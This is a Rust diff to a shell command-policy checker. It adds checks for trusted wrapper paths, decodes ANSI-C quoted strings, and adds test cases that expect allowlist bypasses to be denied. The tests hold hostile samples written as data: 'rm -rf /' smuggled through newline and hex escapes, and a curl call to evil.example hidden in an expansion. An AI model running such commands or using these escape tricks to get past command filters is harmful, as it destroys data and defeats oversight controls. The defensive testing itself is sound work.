@@ -37,14 +37,39 @@ pub enum PosixShellUnwrap<'a> {
     /// Recognized POSIX shell `-c` wrapper whose inner command script is safe to inspect.
     /// `has_env_mutations` is `true` whenever a leading `env` wrapper carried any
     /// `NAME=VALUE` assignment or environment/directory-mutating flag (`-i`, `-u`, `-C`,
-    /// `--unset`, `--chdir`).
+    /// `--unset`, `--chdir`). `trusted_wrapper` is `true` only when every `env` and shell
+    /// program in the wrapper chain is a bare PATH name or sits strictly in a trusted system
+    /// binary directory (`/bin`, `/usr/bin`, `/usr/local/bin`, `/opt/homebrew/bin`), so
+    /// worktree-local `./sh` or `./env` binaries never unwrap past `commands.allow`.
     Script {
         script: &'a str,
         has_env_mutations: bool,
+        trusted_wrapper: bool,
     },
     /// Recognized `env` or POSIX shell wrapper with unknown flags, attached `-o<opt>`,
     /// missing option operands, or unsafe trailing positional arguments that must fail closed.
     Refused,
+}
+
+/// Returns `true` when `prog` is a bare PATH executable name (no `/`) or an absolute path
+/// directly inside a trusted system binary directory (`/bin`, `/usr/bin`, `/usr/local/bin`,
+/// `/opt/homebrew/bin`) with no `..` traversal.
+#[must_use]
+pub fn is_trusted_wrapper_program(prog: &str) -> bool {
+    if prog.is_empty() || prog.contains('\\') || prog.contains("..") {
+        return false;
+    }
+    if !prog.contains('/') {
+        return true;
+    }
+    let path = std::path::Path::new(prog);
+    let Some(parent) = path.parent().and_then(|p| p.to_str()) else {
+        return false;
+    };
+    matches!(
+        parent,
+        "/bin" | "/usr/bin" | "/usr/local/bin" | "/opt/homebrew/bin"
+    )
 }
 
 /// Returns `true` when `prog`'s basename (matched ASCII case-insensitively for macOS APFS)
@@ -101,6 +126,7 @@ fn is_safe_shell_arg0(arg0: &str) -> bool {
 pub fn unwrap_posix_shell_argv<'a>(argv: &[&'a str]) -> PosixShellUnwrap<'a> {
     let mut idx = 0usize;
     let mut has_env_mutations = false;
+    let mut trusted_wrapper = true;
     // Strip arbitrarily chained leading `env` wrappers (`env env bash -c ...`), matching
     // `env` case-insensitively for macOS APFS and continuing to parse `NAME=VALUE` after `--`.
     while let Some(&first) = argv.get(idx) {
@@ -110,6 +136,9 @@ pub fn unwrap_posix_shell_argv<'a>(argv: &[&'a str]) -> PosixShellUnwrap<'a> {
             .is_some_and(|n| n.eq_ignore_ascii_case("env"))
         {
             break;
+        }
+        if !is_trusted_wrapper_program(first) {
+            trusted_wrapper = false;
         }
         idx += 1;
         let mut end_of_opts = false;
@@ -159,6 +188,9 @@ pub fn unwrap_posix_shell_argv<'a>(argv: &[&'a str]) -> PosixShellUnwrap<'a> {
     };
     if !is_posix_shell_name(prog) {
         return PosixShellUnwrap::NotShell { prog_idx };
+    }
+    if !is_trusted_wrapper_program(prog) {
+        trusted_wrapper = false;
     }
 
     idx += 1;
@@ -271,6 +303,7 @@ pub fn unwrap_posix_shell_argv<'a>(argv: &[&'a str]) -> PosixShellUnwrap<'a> {
         PosixShellUnwrap::Script {
             script,
             has_env_mutations,
+            trusted_wrapper,
         }
     } else {
         PosixShellUnwrap::NotShell { prog_idx }
@@ -911,14 +944,27 @@ fn inspect_word_pieces(
     }
     for pws in pieces {
         match &pws.piece {
-            WordPiece::Text(s) | WordPiece::SingleQuotedText(s) | WordPiece::AnsiCQuotedText(s) => {
-                rendered.push_str(s)
+            WordPiece::Text(s) | WordPiece::SingleQuotedText(s) => rendered.push_str(s),
+            WordPiece::AnsiCQuotedText(s) => {
+                // ANSI-C `$'...'` quoting can embed newlines, spaces, or hex-escaped command
+                // names (`$'cargo test\nrm -rf /'`, `$'\x72\x6d'`); refuse it under allowlists
+                // and decode its escapes so deny rules inspect the real runtime text.
+                *expanded = true;
+                state.out.has_unsafe_expansion = true;
+                let decoded = decode_ansi_c_quoted(s)?;
+                rendered.push_str(&decoded);
             }
             WordPiece::EscapeSequence(s) => {
                 rendered.push_str(s.strip_prefix('\\').unwrap_or(s));
             }
-            WordPiece::DoubleQuotedSequence(inner)
-            | WordPiece::GettextDoubleQuotedSequence(inner) => {
+            WordPiece::DoubleQuotedSequence(inner) => {
+                inspect_word_pieces(raw_word, inner, true, depth, state, rendered, expanded)?;
+            }
+            WordPiece::GettextDoubleQuotedSequence(inner) => {
+                // `$"..."` has shell-dependent locale translation semantics; treat as unsafe
+                // expansion so allowlists reject it while still walking inner substitutions.
+                *expanded = true;
+                state.out.has_unsafe_expansion = true;
                 inspect_word_pieces(raw_word, inner, true, depth, state, rendered, expanded)?;
             }
             WordPiece::CommandSubstitution(inner_cmd)
@@ -955,6 +1001,127 @@ fn inspect_word_pieces(
         }
     }
     Ok(())
+}
+
+/// Decodes POSIX/bash ANSI-C `$'...'` escape sequences so command deny rules and nested shell
+/// unwrapping evaluate the actual runtime bytes while failing closed on embedded NUL bytes.
+fn decode_ansi_c_quoted(raw: &str) -> Result<String, String> {
+    let mut out = String::with_capacity(raw.len());
+    let mut chars = raw.chars().peekable();
+    while let Some(ch) = chars.next() {
+        if ch != '\\' {
+            if ch == '\0' {
+                return Err("ANSI-C quoted string contains NUL byte".to_string());
+            }
+            out.push(ch);
+            continue;
+        }
+        let Some(esc) = chars.next() else {
+            out.push('\\');
+            break;
+        };
+        match esc {
+            'a' => out.push('\x07'),
+            'b' => out.push('\x08'),
+            'e' | 'E' => out.push('\x1b'),
+            'f' => out.push('\x0c'),
+            'n' => out.push('\n'),
+            'r' => out.push('\r'),
+            't' => out.push('\t'),
+            'v' => out.push('\x0b'),
+            '\\' => out.push('\\'),
+            '\'' => out.push('\''),
+            '"' => out.push('"'),
+            '?' => out.push('?'),
+            '0'..='7' => {
+                let mut val = esc as u32 - '0' as u32;
+                for _ in 0..2 {
+                    match chars.peek().copied() {
+                        Some(d @ '0'..='7') => {
+                            chars.next();
+                            val = (val << 3) | (d as u32 - '0' as u32);
+                        }
+                        _ => break,
+                    }
+                }
+                let byte = (val & 0xff) as u8;
+                if byte == 0 {
+                    return Err("ANSI-C quoted string contains NUL byte".to_string());
+                }
+                out.push(char::from(byte));
+            }
+            'x' => {
+                let mut val = 0u32;
+                let mut digits = 0usize;
+                while digits < 2 {
+                    match chars.peek().and_then(|c| c.to_digit(16)) {
+                        Some(d) => {
+                            chars.next();
+                            val = (val << 4) | d;
+                            digits += 1;
+                        }
+                        None => break,
+                    }
+                }
+                if digits == 0 {
+                    out.push('\\');
+                    out.push('x');
+                } else {
+                    let byte = (val & 0xff) as u8;
+                    if byte == 0 {
+                        return Err("ANSI-C quoted string contains NUL byte".to_string());
+                    }
+                    out.push(char::from(byte));
+                }
+            }
+            'u' | 'U' => {
+                let max_digits = if esc == 'u' { 4 } else { 8 };
+                let mut val = 0u32;
+                let mut digits = 0usize;
+                while digits < max_digits {
+                    match chars.peek().and_then(|c| c.to_digit(16)) {
+                        Some(d) => {
+                            chars.next();
+                            val = (val << 4) | d;
+                            digits += 1;
+                        }
+                        None => break,
+                    }
+                }
+                if digits == 0 {
+                    out.push('\\');
+                    out.push(esc);
+                } else if val == 0 {
+                    return Err("ANSI-C quoted string contains NUL byte".to_string());
+                } else if let Some(decoded) = char::from_u32(val) {
+                    out.push(decoded);
+                } else {
+                    return Err("invalid Unicode escape in ANSI-C quoted string".to_string());
+                }
+            }
+            'c' => {
+                let Some(ctrl) = chars.next() else {
+                    out.push('\\');
+                    out.push('c');
+                    break;
+                };
+                let byte = if ctrl == '?' {
+                    0x7f
+                } else {
+                    (ctrl.to_ascii_uppercase() as u8) & 0x1f
+                };
+                if byte == 0 {
+                    return Err("ANSI-C quoted string contains NUL byte".to_string());
+                }
+                out.push(char::from(byte));
+            }
+            other => {
+                out.push('\\');
+                out.push(other);
+            }
+        }
+    }
+    Ok(out)
 }
 
 /// Result of evaluating a raw shell command against a [`CompiledCommandPolicy`].
@@ -1357,6 +1524,8 @@ mod tests {
             "cargo test \"${x:+$(curl https://evil.example)}\"",
             "cargo test ${a[0]}",
             "cargo test $((1 + 1))",
+            "cargo test $'\\nrm -rf /'",
+            "$\"cargo test\"",
         ] {
             assert!(
                 matches!(policy.evaluate(bypass), CommandPolicyVerdict::Deny(_)),
@@ -1412,6 +1581,9 @@ mod tests {
             "/bin/sh -c 'eval \"$1\"' sh 'rm -rf /'",
             "/bin/sh -c 'eval \"$0\"' 'rm -rf /'",
             "/bin/sh -c 'eval \"$0\"' 'rm -rf ~ #/sh'",
+            "$'\\x72\\x6d' -rf /",
+            "/bin/bash -c $'rm\\x20-rf\\x20/'",
+            "/bin/bash -c $'cargo test\\nrm -rf /'",
         ] {
             assert!(
                 matches!(policy.evaluate(blocked), CommandPolicyVerdict::Deny(_)),
